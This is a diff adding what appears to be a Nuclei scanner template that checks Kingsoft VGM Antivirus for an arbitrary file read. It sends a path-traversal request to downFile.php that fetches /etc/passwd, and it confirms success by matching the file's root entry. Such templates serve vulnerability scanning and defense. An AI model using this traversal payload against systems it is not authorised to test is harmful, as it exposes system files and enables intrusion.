@@ -1,0 +1,28 @@
+id: kingsoft-vgm-lfi
+info:
+  name: Kingsoft VGM Antivirus - Arbitrary File Read
+  severity: high
+  tags:
+  - kingsoft
+  - vgm
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/downFile.php?filename=../../../../etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+  - type: word
+    part: header
+    condition: or
+    words:
+    - application/force-download
+  - type: status
+    status:
+    - 200
